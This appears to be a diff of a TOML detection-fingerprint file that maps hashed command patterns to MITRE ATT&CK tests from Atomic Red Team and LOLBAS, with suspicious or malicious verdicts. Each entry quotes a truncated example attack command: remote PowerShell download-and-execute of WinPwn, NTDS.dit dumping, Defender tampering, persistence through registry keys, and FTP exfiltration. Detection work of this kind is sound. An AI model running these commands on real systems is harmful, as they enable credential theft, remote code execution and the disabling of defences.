+label = "T1020 IcedID Botnet HTTP PUT [exfiltration]"
+tests = ["T1020 IcedID Botnet HTTP PUT [exfiltration]"]
+mitre = "T1020"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
 # example: $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t' iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3
 [[fingerprint]]
 type = "structural"
@@ -10482,6 +10504,16 @@ tests = ["T1134.002 WinPwn - Get SYSTEM shell - Pop System Shell using Token Man
 mitre = "T1134.002"
 source = "atomic"
 verdict = "MALICIOUS"
+
+# example: $SamAccountName = 'T1136.002_Admin' $AccountPassword = ConvertTo-SecureString 'T1136_pass123!' -AsPlainText -Force Add-Type -AssemblyName System.DirectoryServic
+[[fingerprint]]
+type = "structural"
+value = "a471242cfb9571c8"
+label = "T1136.002 Create a new Domain Account using PowerShell [persistence]"
+tests = ["T1136.002 Create a new Domain Account using PowerShell [persistence]"]
+mitre = "T1136.002"
+source = "atomic"
+verdict = "SUSPICIOUS"
 
 # example: wmic logicaldisk get deviceid, freespace, size, volumeserialnumber
 [[fingerprint]]
@@ -10571,6 +10603,16 @@ mitre = "T1553.005"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
+# example: $input_table = "osk.exe, sethc.exe, utilman.exe, magnify.exe, narrator.exe, DisplaySwitch.exe, atbroker.exe".split(",") $Name = "Debugger" $Value = "C:\windows\
+[[fingerprint]]
+type = "structural"
+value = "a687fc152a52121d"
+label = "Shared pattern in 2 attack tests (T1546.008), e.g. T1546.008 Attaches Command Prompt as a Debugger to a List of Target Processes [persistence]"
+tests = ["T1546.008 Attaches Command Prompt as a Debugger to a List of Target Processes [persistence]", "T1546.008 Attaches Command Prompt as a Debugger to a List of Target Processes [privilege-escalation]"]
+mitre = "T1546.008"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
 # example: Get-ADUser -Filter 'useraccountcontrol -band 4194304' -Properties useraccountcontrol | Format-Table name
 [[fingerprint]]
 type = "structural"
@@ -10629,6 +10671,15 @@ tests = ["T1016 List Windows Firewall Rules [discovery]"]
 mitre = "T1016"
 source = "atomic"
 
+# example: $URL_Regex = '(htt(p|s))://([\w-]+\.)+[\w-]+(/[\w- ./?%&=]*)*?' $History = Get-Content -Path "$Env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\History" | Sele
+[[fingerprint]]
+type = "structural"
+value = "a74b776baf5981eb"
+label = "T1217 Extract Edge Browsing History [discovery]"
+tests = ["T1217 Extract Edge Browsing History [discovery]"]
+mitre = "T1217"
+source = "atomic"
+
 # example: msedge.exe --headless --enable-logging --disable-gpu --dump-dom "{REMOTEURL:.base64.html}" > {PATH:.b64}
 [[fingerprint]]
 type = "structural"
@@ -10638,16 +10689,6 @@ tests = ["T1105 Msedge.exe: Download - Edge will silently download the file. Fil
 mitre = "T1105"
 source = "lolbas"
 verdict = "SUSPICIOUS"
-
-# example: $RunOnceKey = "HKLM:\Software\Microsoft\Windows\CurrentVersion\RunOnce" set-itemproperty $RunOnceKey "NextRun" 'powershell.exe "IEX (New-Object Net.WebClient).D
-[[fingerprint]]
-type = "structural"
-value = "a7fb9eca39dab51f"
-label = "Shared pattern in 2 attack tests (T1547.001), e.g. T1547.001 PowerShell Registry RunOnce [persistence]"
-tests = ["T1547.001 PowerShell Registry RunOnce [persistence]", "T1547.001 PowerShell Registry RunOnce [privilege-escalation]"]
-mitre = "T1547.001"
-source = "atomic"
-verdict = "MALICIOUS"
 
 # example: Invoke-CimMethod -ClassName Win32_Product -MethodName Install -Arguments @{ PackageLocation = 'PathToAtomicsFolder\T1218.007\bin\T1218.007_DLL.msi' }
 [[fingerprint]]
@@ -10814,6 +10855,16 @@ value = "ab41abc49c3b34ec"
 label = "Shared pattern in 2 attack tests (T1055), e.g. T1055 Process Injection with Go using CreateThread WinAPI [privilege-escalation]"
 tests = ["T1055 Process Injection with Go using CreateThread WinAPI [privilege-escalation]", "T1055 Process Injection with Go using CreateThread WinAPI [stealth]"]
 mitre = "T1055"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
+# example: $registryPath = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Windows Defender Exploit Guard\ASR\Rules" if (-not (Test-Path $registryPath)) { New-Item -Pa
+[[fingerprint]]
+type = "structural"
+value = "ab8c8c421b4461f9"
+label = "T1685 Delete Microsoft Defender ASR Rules - GPO [defense-impairment]"
+tests = ["T1685 Delete Microsoft Defender ASR Rules - GPO [defense-impairment]"]
+mitre = "T1685"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
@@ -11163,6 +11214,16 @@ tests = ["T1087.002 Enumerate Active Directory for Unconstrained Delegation [dis
 mitre = "T1087.002"
 source = "atomic"
 
+# example: $VM = "Atomic VM" New-VM -Name $VM -Generation 2 Set-VMFirmware $VM -EnableSecureBoot Off Start-VM $VM
+[[fingerprint]]
+type = "structural"
+value = "b45dc6872fecae2e"
+label = "T1564.006 Create and start Hyper-V virtual machine [stealth]"
+tests = ["T1564.006 Create and start Hyper-V virtual machine [stealth]"]
+mitre = "T1564.006"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
 # example: New-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\{B6D775EF-1436-4FE6-BAD3-9E436319E218}" -Name Enabled -Value 
 [[fingerprint]]
 type = "structural"
@@ -11421,16 +11482,6 @@ mitre = "T1018"
 source = "atomic"
 verdict = "MALICIOUS"
 
-# example: cd "PathToAtomicsFolder\ExternalPayloads\" Import-Module .\Extract-Invoke-PSImage.ps1 $extractedScript=Extract-Invoke-PSImage -Image "PathToAtomicsFolder\T1001.
-[[fingerprint]]
-type = "structural"
-value = "b9221670884da8b6"
-label = "T1001.002 Embedded Script in Image Execution via Extract-Invoke-PSImage [command-and-control]"
-tests = ["T1001.002 Embedded Script in Image Execution via Extract-Invoke-PSImage [command-and-control]"]
-mitre = "T1001.002"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: if not exist "%TEMP%\AtomicTest_T1555_005_Cmd\AtomicTest_Vault.kdbx\.." mkdir "%TEMP%\AtomicTest_T1555_005_Cmd\AtomicTest_Vault.kdbx\.." echo KeePassHeaderSim >
 [[fingerprint]]
 type = "structural"
@@ -11458,16 +11509,6 @@ value = "b981ae28f0b5656d"
 label = "Shared pattern in 2 attack tests (T1112), e.g. T1112 Activate Windows NoControlPanel Group Policy Feature [defense-impairment]"
 tests = ["T1112 Activate Windows NoControlPanel Group Policy Feature [defense-impairment]", "T1112 Activate Windows NoControlPanel Group Policy Feature [persistence]"]
 mitre = "T1112"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
-# example: $SamAccountName = 'T1136.002_Admin' $AccountPassword = ConvertTo-SecureString 'T1136_pass123!' -AsPlainText -Force Add-Type -AssemblyName System.DirectoryServic
-[[fingerprint]]
-type = "structural"
-value = "b99699aa8ebfae4d"
-label = "T1136.002 Create a new Domain Account using PowerShell [persistence]"
-tests = ["T1136.002 Create a new Domain Account using PowerShell [persistence]"]
-mitre = "T1136.002"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
@@ -11539,16 +11580,6 @@ label = "T1003.003 ntdsutil.exe: Dump - Dump NTDS.dit into folder"
 tests = ["T1003.003 ntdsutil.exe: Dump - Dump NTDS.dit into folder"]
 mitre = "T1003.003"
 source = "lolbas"
-verdict = "MALICIOUS"
-
-# example: # Enable SeDebugPrivilege Add-Type -TypeDefinition @" using System; using System.Runtime.InteropServices; public class TokenAdjuster { [DllImport("advapi32.dll"
-[[fingerprint]]
-type = "structural"
-value = "bb5d346e8f184f0c"
-label = "T1685 Freeze PPL-protected process with EDR-Freeze [defense-impairment]"
-tests = ["T1685 Freeze PPL-protected process with EDR-Freeze [defense-impairment]"]
-mitre = "T1685"
-source = "atomic"
 verdict = "MALICIOUS"
 
 # example: Start-Process -Wait -FilePath "PathToAtomicsFolder\..\ExternalPayloads\T1219_UltraViewer.exe" -Argument "/silent" -PassThru Start-Process 'C:\Program Files (x86
@@ -11631,6 +11662,16 @@ mitre = "T1068"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
+# example: $Target = "C:\Windows\System32\calc.exe" $ShortcutLocation = "$home\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\calc_exe.lnk" $WScriptShell = 
+[[fingerprint]]
+type = "structural"
+value = "bd97b9a8ba2bba3b"
+label = "Shared pattern in 2 attack tests (T1547.001), e.g. T1547.001 Add Executable Shortcut Link to User Startup Folder [persistence]"
+tests = ["T1547.001 Add Executable Shortcut Link to User Startup Folder [persistence]", "T1547.001 Add Executable Shortcut Link to User Startup Folder [privilege-escalation]"]
+mitre = "T1547.001"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
 # example: Send-MailMessage -From test@corp.com -To test@corp.com -Subject "T1048.003 Atomic Test" -Attachments C:\Windows\System32\notepad.exe -SmtpServer 127.0.0.1
 [[fingerprint]]
 type = "structural"
@@ -11679,6 +11720,16 @@ label = "T1218 Pcwrun.exe: Execute - Open the target .EXE file with the Program 
 tests = ["T1218 Pcwrun.exe: Execute - Open the target .EXE file with the Program Compatibility Wizard."]
 mitre = "T1218"
 source = "lolbas"
+verdict = "SUSPICIOUS"
+
+# example: $scriptContent = "# Simulated embedded payload carrier`r`n" + "`$embeddedPayload = 'TVqQAAMAAAAEAAAA//8A'" Set-Content -Path "$env:TEMP\T1027_009_carrier.ps1" -
+[[fingerprint]]
+type = "structural"
+value = "bf23cff2b5e3fb30"
+label = "T1027.009 Embed Base64 Payload String in PowerShell Script Carrier [stealth]"
+tests = ["T1027.009 Embed Base64 Payload String in PowerShell Script Carrier [stealth]"]
+mitre = "T1027.009"
+source = "atomic"
 verdict = "SUSPICIOUS"
 
 # example: auditpol /set /category:"Account Logon" /success:disable /failure:disable auditpol /set /category:"Logon/Logoff" /success:disable /failure:disable auditpol /set
@@ -11771,16 +11822,6 @@ mitre = "T1027.018"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
-# example: # Registry setting to "Trust access to the VBA project object model" in Word $registryKey = "HKCU:Software\Microsoft\Office\16.0\Word\Security" $registryValue =
-[[fingerprint]]
-type = "structural"
-value = "c1c5d124bdc07ab4"
-label = "T1137.001 Injecting a Macro into the Word Normal.dotm Template for Persistence via PowerShell [persistence]"
-tests = ["T1137.001 Injecting a Macro into the Word Normal.dotm Template for Persistence via PowerShell [persistence]"]
-mitre = "T1137.001"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: rundll32.exe desk.cpl,InstallScreenSaver {PATH_SMB:.scr}
 [[fingerprint]]
 type = "structural"
@@ -11851,16 +11892,6 @@ mitre = "T1112"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
-# example: # Import the required test harness function, Invoke-BuildAndInvokeInstallUtilAssembly . "PathToAtomicsFolder\T1218.004\src\InstallUtilTestHarness.ps1" $Installe
-[[fingerprint]]
-type = "structural"
-value = "c31794a6574a326a"
-label = "T1218.004 InstallUtil Uninstall method call - /U variant [stealth]"
-tests = ["T1218.004 InstallUtil Uninstall method call - /U variant [stealth]"]
-mitre = "T1218.004"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1') sess
 [[fingerprint]]
 type = "structural"
@@ -11921,16 +11952,6 @@ mitre = "T1218.011"
 source = "lolbas"
 verdict = "SUSPICIOUS"
 
-# example: $url = "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/click-fix.bat" $outfile = "$env:TEMP\click-fix.bat" Invoke-We
-[[fingerprint]]
-type = "structural"
-value = "c479bb1b6c98f13c"
-label = "T1204.002 Simulate Click-Fix via Downloaded BAT File [execution]"
-tests = ["T1204.002 Simulate Click-Fix via Downloaded BAT File [execution]"]
-mitre = "T1204.002"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: if (Test-Path "$env:TEMP\T1027_009_carrier.exe") { Remove-Item "$env:TEMP\T1027_009_carrier.exe" -Force -ErrorAction SilentlyContinue } [System.IO.File]::WriteA
 [[fingerprint]]
 type = "structural"
@@ -11981,16 +12002,6 @@ mitre = "T1567.004"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
-# example: $orgLegalNoticeCaption = (Get-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System -Name LegalNoticeCaption).LegalNoticeCaption $orgLega
-[[fingerprint]]
-type = "structural"
-value = "c6234a089f562102"
-label = "T1491.001 Configure LegalNoticeCaption and LegalNoticeText registry keys to display ransom message [impact]"
-tests = ["T1491.001 Configure LegalNoticeCaption and LegalNoticeText registry keys to display ransom message [impact]"]
-mitre = "T1491.001"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows" reg query HKLM\Software\Microsoft\Windows\CurrentVersion\RunServicesOnce reg query HKCU\So
 [[fingerprint]]
 type = "structural"
@@ -12001,13 +12012,13 @@ mitre = "T1012"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
-# example: $termsrvDll = "C:\Windows\System32\termsrv.dll" $ACL = Get-Acl $termsrvDll $permission = "Administrators","FullControl","Allow" $accessRule = New-Object System.
+# example: $startingDirectory = "C:\Users" $outputZip = "PathToAtomicsFolder\..\ExternalPayloads\T1005" $fileExtensionsString = ".doc, .docx, .txt" $fileExtensions = $file
 [[fingerprint]]
 type = "structural"
-value = "c6976d0fb90ddcc9"
-label = "T1505.005 Simulate Patching termsrv.dll [persistence]"
-tests = ["T1505.005 Simulate Patching termsrv.dll [persistence]"]
-mitre = "T1505.005"
+value = "c66b254ee48600b3"
+label = "T1005 Search files of interest and save them to a single zip file (Windows) [collection]"
+tests = ["T1005 Search files of interest and save them to a single zip file (Windows) [collection]"]
+mitre = "T1005"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
@@ -12101,16 +12112,6 @@ mitre = "T1219"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
-# example: $startingDirectory = "C:\Users" $outputZip = "PathToAtomicsFolder\..\ExternalPayloads\T1005" $fileExtensionsString = ".doc, .docx, .txt" $fileExtensions = $file
-[[fingerprint]]
-type = "structural"
-value = "c7aff948e98148b0"
-label = "T1005 Search files of interest and save them to a single zip file (Windows) [collection]"
-tests = ["T1005 Search files of interest and save them to a single zip file (Windows) [collection]"]
-mitre = "T1005"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: msedgewebview2.exe --no-sandbox --browser-subprocess-path="{PATH_ABSOLUTE:.exe}"
 [[fingerprint]]
 type = "structural"
@@ -12138,6 +12139,16 @@ value = "c8323c138709fe4f"
 label = "Shared pattern in 2 attack tests (T1547.012), e.g. T1547.012 Print Processors [persistence]"
 tests = ["T1547.012 Print Processors [persistence]", "T1547.012 Print Processors [privilege-escalation]"]
 mitre = "T1547.012"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
+# example: $path = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\UX Configuration"; if (-not (Test-Path -Path $path)) { New-Item -Path $path -Force | Out-Null }; Set
+[[fingerprint]]
+type = "structural"
+value = "c832b16f882250a6"
+label = "T1685.003 T1685.003 - Modify Windows Defender Notification Settings via Registry [defense-impairment]"
+tests = ["T1685.003 T1685.003 - Modify Windows Defender Notification Settings via Registry [defense-impairment]"]
+mitre = "T1685.003"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
@@ -12189,6 +12200,15 @@ tests = ["T1558.001 Crafting Active Directory golden tickets with Rubeus [creden
 mitre = "T1558.001"
 source = "atomic"
 verdict = "MALICIOUS"
+
+# example: $Username = (whoami).Split('\')[1] $URL_Regex = '(htt(p|s))://([\w-]+\.)+[\w-]+(/[\w- ./?%&=]*)*?' $History = Get-Content -Path "$Env:systemdrive\Users\$UserNam
+[[fingerprint]]
+type = "structural"
+value = "c96491cbcfd17d9a"
+label = "T1217 Extract chrome Browsing History [discovery]"
+tests = ["T1217 Extract chrome Browsing History [discovery]"]
+mitre = "T1217"
+source = "atomic"
 
 # example: $wdApp = New-Object -COMObject "Word.Application" if(-not $wdApp.path.contains("Program Files (x86)")) { Write-Host "64-bit Office" Copy "PathToAtomicsFolder\T1
 [[fingerprint]]
@@ -12434,6 +12454,16 @@ value = "cd348a4202920238"
 label = "T1685 WMIC Tamper with Windows Defender Evade Scanning Folder [defense-impairment]"
 tests = ["T1685 WMIC Tamper with Windows Defender Evade Scanning Folder [defense-impairment]"]
 mitre = "T1685"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
+# example: $key= "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\Domains\bad-domain.com\" $name ="bad-subdomain" new-item $key -Name $name -Forc
+[[fingerprint]]
+type = "structural"
+value = "cd4b23729b728255"
+label = "Shared pattern in 2 attack tests (T1112), e.g. T1112 Add domain to Trusted sites Zone [defense-impairment]"
+tests = ["T1112 Add domain to Trusted sites Zone [defense-impairment]", "T1112 Add domain to Trusted sites Zone [persistence]"]
+mitre = "T1112"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
@@ -12805,16 +12835,6 @@ mitre = "T1205.002"
 source = "atomic"
 verdict = "MALICIOUS"
 
-# example: $profilesPath = "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\NetworkList\Profiles" Get-ChildItem $profilesPath | ForEach-Object { Set-ItemProperty $_.PSP
-[[fingerprint]]
-type = "structural"
-value = "d3a501e112107dcc"
-label = "T1686.003 Set All Network Profiles to Private via Registry [defense-impairment]"
-tests = ["T1686.003 Set All Network Profiles to Private via Registry [defense-impairment]"]
-mitre = "T1686.003"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: reg add "HKLM\SOFTWARE\Policies\Microsoft\FIDO" /v "AllowExternalDeviceSignon" /t REG_DWORD /d 0 /f
 [[fingerprint]]
 type = "structural"
@@ -12891,6 +12911,16 @@ value = "d55e09310d4972b0"
 label = "Shared pattern in 2 attack tests (T1547.001), e.g. T1547.001 Change Startup Folder - HKLM Modify User Shell Folders Common Startup Value [persistence]"
 tests = ["T1547.001 Change Startup Folder - HKLM Modify User Shell Folders Common Startup Value [persistence]", "T1547.001 Change Startup Folder - HKLM Modify User Shell Folders Common Startup Value [privilege-escalation]"]
 mitre = "T1547.001"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
+# example: # Import the required test harness function, Invoke-BuildAndInvokeInstallUtilAssembly . "PathToAtomicsFolder\T1218.004\src\InstallUtilTestHarness.ps1" $Installe
+[[fingerprint]]
+type = "structural"
+value = "d57493912f82b089"
+label = "T1218.004 InstallHelper method call [stealth]"
+tests = ["T1218.004 InstallHelper method call [stealth]"]
+mitre = "T1218.004"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
@@ -13030,6 +13060,16 @@ value = "d716c6ef5944f723"
 label = "T1614.001 Discover System Language with WMIC [discovery]"
 tests = ["T1614.001 Discover System Language with WMIC [discovery]"]
 mitre = "T1614.001"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
+# example: # Check if the folder exists, create it if it doesn't $folderPath = "C:\temp" if (-Not (Test-Path -Path $folderPath)) { New-Item -Path $folderPath -ItemType Dir
+[[fingerprint]]
+type = "structural"
+value = "d759fcfbd2ee7bfc"
+label = "T1105 Windows push file using scp.exe [command-and-control]"
+tests = ["T1105 Windows push file using scp.exe [command-and-control]"]
+mitre = "T1105"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
@@ -13431,16 +13471,6 @@ mitre = "T1558.003"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
-# example: $Dir_to_copy = "$env:windir\temp" $ftp = "ftp://127.0.0.1/" $web_client = New-Object System.Net.WebClient $web_client.Credentials = New-Object System.Net.Networ
-[[fingerprint]]
-type = "structural"
-value = "de3fe4e0757f5f74"
-label = "T1048.003 MAZE FTP Upload [exfiltration]"
-tests = ["T1048.003 MAZE FTP Upload [exfiltration]"]
-mitre = "T1048.003"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: wmic.exe process get brief /format:"{PATH_SMB:.xsl}"
 [[fingerprint]]
 type = "structural"
@@ -13449,6 +13479,16 @@ label = "T1218 Wmic.exe: Execute - Executes JScript or VBScript embedded in the 
 tests = ["T1218 Wmic.exe: Execute - Executes JScript or VBScript embedded in the target remote XSL stylsheet."]
 mitre = "T1218"
 source = "lolbas"
+verdict = "SUSPICIOUS"
+
+# example: $registryPath = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Policy Manager" if (-not (Test-Path $registryPath)) { New-Item -Path $registryPath -Force Wr
+[[fingerprint]]
+type = "structural"
+value = "de7973997dc8f177"
+label = "T1685 Delete Microsoft Defender ASR Rules - InTune [defense-impairment]"
+tests = ["T1685 Delete Microsoft Defender ASR Rules - InTune [defense-impairment]"]
+mitre = "T1685"
+source = "atomic"
 verdict = "SUSPICIOUS"
 
 # example: odbcconf INSTALLDRIVER "lolbas-project|Driver={PATH_ABSOLUTE:.dll}|APILevel=2" odbcconf configsysdsn "lolbas-project" "DSN=lolbas-project"
@@ -13609,16 +13649,6 @@ mitre = "T1036.007"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
-# example: $Server = "127.0.0.1" $User = if ("") { "\$ENV:USERNAME" } else { "$ENV:USERNAME" } $Password = "1password2!" cmdkey /generic:TERMSRV/$Server /user:$User /pass:
-[[fingerprint]]
-type = "structural"
-value = "e1d9d6cf32e87f02"
-label = "T1021.001 RDP to Remote Host [lateral-movement]"
-tests = ["T1021.001 RDP to Remote Host [lateral-movement]"]
-mitre = "T1021.001"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings" /v ProxyServer /t REG_SZ /d "proxy.atomic-test.com:8080" /f
 [[fingerprint]]
 type = "structural"
@@ -13668,6 +13698,16 @@ mitre = "T1205.002"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
+# example: $path = "HKCU:\Software\Microsoft\Command Processor" if (!(Test-Path -path $path)){ New-Item -ItemType Key -Path $path } New-ItemProperty -Path $path -Name "Aut
+[[fingerprint]]
+type = "structural"
+value = "e31e850309188b2a"
+label = "Shared pattern in 2 attack tests (T1546), e.g. T1546 HKCU - Persistence using CommandProcessor AutoRun key (Without Elevation) [persistence]"
+tests = ["T1546 HKCU - Persistence using CommandProcessor AutoRun key (Without Elevation) [persistence]", "T1546 HKCU - Persistence using CommandProcessor AutoRun key (Without Elevation) [privilege-escalation]"]
+mitre = "T1546"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
 # example: dsdbutil.exe "activate instance ntds" "snapshot" "mount {GUID}" "quit" "quit"
 [[fingerprint]]
 type = "structural"
@@ -13676,26 +13716,6 @@ label = "T1003.003 dsdbutil.exe: Dump - Mounting the snapshot with its GUID"
 tests = ["T1003.003 dsdbutil.exe: Dump - Mounting the snapshot with its GUID"]
 mitre = "T1003.003"
 source = "lolbas"
-verdict = "SUSPICIOUS"
-
-# example: $input_table = "osk.exe, sethc.exe, utilman.exe, magnify.exe, narrator.exe, DisplaySwitch.exe, atbroker.exe".split(",") $Name = "Debugger" $Value = "C:\windows\
-[[fingerprint]]
-type = "structural"
-value = "e3c234c3f79ea450"
-label = "Shared pattern in 2 attack tests (T1546.008), e.g. T1546.008 Attaches Command Prompt as a Debugger to a List of Target Processes [persistence]"
-tests = ["T1546.008 Attaches Command Prompt as a Debugger to a List of Target Processes [persistence]", "T1546.008 Attaches Command Prompt as a Debugger to a List of Target Processes [privilege-escalation]"]
-mitre = "T1546.008"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
-# example: # Check if the folder exists, create it if it doesn't $folderPath = "C:\temp" if (-Not (Test-Path -Path $folderPath)) { New-Item -Path $folderPath -ItemType Dir
-[[fingerprint]]
-type = "structural"
-value = "e3c9cf1ca1f3b08e"
-label = "T1105 Windows push file using sftp.exe [command-and-control]"
-tests = ["T1105 Windows push file using sftp.exe [command-and-control]"]
-mitre = "T1105"
-source = "atomic"
 verdict = "SUSPICIOUS"
 
 # example: type {PATH_ABSOLUTE} > {PATH_SMB}
@@ -13905,6 +13925,16 @@ tests = ["T1087.002 Suspicious LAPS Attributes Query with Get-ADComputer all pro
 mitre = "T1087.002"
 source = "atomic"
 
+# example: $callbackIP = "127.0.0.1" Add-Type @" using System; using System.Net; using System.Net.Sockets; public class TopinambourCallback { public static void Connect(st
+[[fingerprint]]
+type = "structural"
+value = "e5b2f0e78e9b99c6"
+label = "T1095 Turla Topinambour TCP Callback via Inline .NET [command-and-control]"
+tests = ["T1095 Turla Topinambour TCP Callback via Inline .NET [command-and-control]"]
+mitre = "T1095"
+source = "atomic"
+verdict = "SUSPICIOUS"
+
 # example: $PasswordDBLocation = get-childitem -path "$env:appdata\Mozilla\Firefox\Profiles\*.default-release\" cmd /c PathToAtomicsFolder\..\ExternalPayloads\venv_t1555.0
 [[fingerprint]]
 type = "structural"
@@ -13934,16 +13964,6 @@ tests = ["T1053.005 Scheduled Task Persistence via CompMgmt.msc [execution]", "T
 mitre = "T1053.005"
 source = "atomic"
 verdict = "MALICIOUS"
-
-# example: $callbackIP = "127.0.0.1" Add-Type @" using System; using System.Net; using System.Net.Sockets; public class TopinambourCallback { public static void Connect(st
-[[fingerprint]]
-type = "structural"
-value = "e643d8ffb5b85b25"
-label = "T1095 Turla Topinambour TCP Callback via Inline .NET [command-and-control]"
-tests = ["T1095 Turla Topinambour TCP Callback via Inline .NET [command-and-control]"]
-mitre = "T1095"
-source = "atomic"
-verdict = "SUSPICIOUS"
 
 # example: New-Item -Path HKLM:\SOFTWARE\Policies\Microsoft\Windows\EventLog\Setup -Force Set-ItemProperty -Path HKLM:\SOFTWARE\Policies\Microsoft\Windows\EventLog\Setup -
 [[fingerprint]]
@@ -14013,16 +14033,6 @@ label = "Shared pattern in 2 attack tests (T1218), e.g. T1218 Update.exe: AWL By
 tests = ["T1218 Update.exe: AWL Bypass - The above binary will go to url and look for RELEASES file, download and install", "T1218 Update.exe: Execute - The above binary will go to url and look for RELEASES file, download and install"]
 mitre = "T1218"
 source = "lolbas"
-verdict = "SUSPICIOUS"
-
-# example: $path = "HKLM:\SOFTWARE\Microsoft\Security Health"; if (-not (Test-Path -Path $path)) { New-Item -Path $path -Force | Out-Null }; Set-ItemProperty -Path $path -
-[[fingerprint]]
-type = "structural"
-value = "e6ecfc51183a93d3"
-label = "T1685.003 T1685.003 - Modify Security Health UI Configuration Registry Keys [defense-impairment]"
-tests = ["T1685.003 T1685.003 - Modify Security Health UI Configuration Registry Keys [defense-impairment]"]
-mitre = "T1685.003"
-source = "atomic"
 verdict = "SUSPICIOUS"
 
 # example: iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1') Kerb
@@ -14123,16 +14133,6 @@ label = "T1518.001 Wmic.exe: Execute - Executes WMIC to gather the existing Anti
 tests = ["T1518.001 Wmic.exe: Execute - Executes WMIC to gather the existing Antivirus or EDR solution installed on the "]
 mitre = "T1518.001"
 source = "lolbas"
-verdict = "SUSPICIOUS"
-
-# example: # Extract line with IP address from the syslog configuration output PathToAtomicsFolder\..\ExternalPayloads\plink.exe -ssh atomic.local -l root -pw n/a -m PathT
-[[fingerprint]]
-type = "structural"
-value = "e905e8d8d37c9daa"
-label = "T1560.001 ESXi - Remove Syslog remote IP [collection]"
-tests = ["T1560.001 ESXi - Remove Syslog remote IP [collection]"]
-mitre = "T1560.001"
-source = "atomic"
 verdict = "SUSPICIOUS"
 
 # example: rundll32.exe url.dll,OpenURL "PathToAtomicsFolder\T1218.011\src\index.hta" rundll32.exe URL.dll,FileProtocolHandler "PathToAtomicsFolder\T1218.011\src\akteullen
@@ -14265,26 +14265,6 @@ mitre = "T1569.002"
 source = "atomic"
 verdict = "SUSPICIOUS"
 
-# example: # Chromium $chromium = "https://commondatastorage.googleapis.com/chromium-browser-snapshots/Win_x64/1153778/chrome-win.zip" # uBlock Origin Lite to test side-lo
-[[fingerprint]]
-type = "structural"
-value = "eb5748ea28323341"
-label = "T1176 Google Chrome Load Unpacked Extension With Command Line [persistence]"
-tests = ["T1176 Google Chrome Load Unpacked Extension With Command Line [persistence]"]
-mitre = "T1176"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
-# example: $encodedString = "WDVPIVAlQEFQWzRcUFpYNTQoUF4pN0NDKTd9JEVJQ0FSLVNUQU5EQVJELUFOVElWSVJVUy1URVNULUZJTEUhJEgrSCo=" $bytes = [System.Convert]::FromBase64String($enc
-[[fingerprint]]
-type = "structural"
-value = "eb967fc4fe509644"
-label = "T1027.013 Decode Eicar File and Write to File [stealth]"
-tests = ["T1027.013 Decode Eicar File and Write to File [stealth]"]
-mitre = "T1027.013"
-source = "atomic"
-verdict = "SUSPICIOUS"
-
 # example: vsls-agent.exe --agentExtensionPath {PATH_ABSOLUTE:.dll}
 [[fingerprint]]
 type = "structural"
@@ -14313,6 +14293,16 @@ label = "T1218.010 Regsvr32.exe: Execute - Execute code in a DLL. The code must 
 tests = ["T1218.010 Regsvr32.exe: Execute - Execute code in a DLL. The code must be inside the exported function `DllRegiste"]
 mitre = "T1218.010"
 source = "lolbas"
+verdict = "SUSPICIOUS"
+
+# example: $Dir_to_copy = "$env:windir\temp" $ftp = "ftp://127.0.0.1/" $web_client = New-Object System.Net.WebClient $web_client.Credentials = New-Object System.Net.Networ
+[[fingerprint]]
+type = "structural"
